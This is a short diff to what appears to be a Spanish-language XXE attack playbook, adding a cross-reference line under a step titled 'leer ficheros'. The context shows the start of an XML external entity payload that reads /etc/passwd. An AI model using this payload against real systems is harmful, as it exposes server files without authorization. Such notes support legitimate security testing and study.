@@ -39,6 +39,8 @@ Localiza qué elemento se refleja —si al enviar el formulario la respuesta mue
 
 # Paso 2: leer ficheros
 
+La tabla de objetivos por retorno, y qué respuesta significa qué, está condensada en [[21 - Playbook de XXE]].
+
 ```xml
 <!DOCTYPE email [
   <!ENTITY company SYSTEM "file:///etc/passwd">
